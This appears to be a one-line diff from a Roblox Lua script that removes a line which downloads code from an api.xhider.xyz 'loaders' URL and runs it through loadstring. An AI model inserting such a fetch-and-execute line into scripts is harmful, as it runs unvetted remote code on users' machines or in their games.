@@ -1,1 +1,0 @@
-loadstring(game:HttpGet("https://api.xhider.xyz/files/v4/loaders/641b4bdfba18a482b884ff700181ba7b.lua"))()
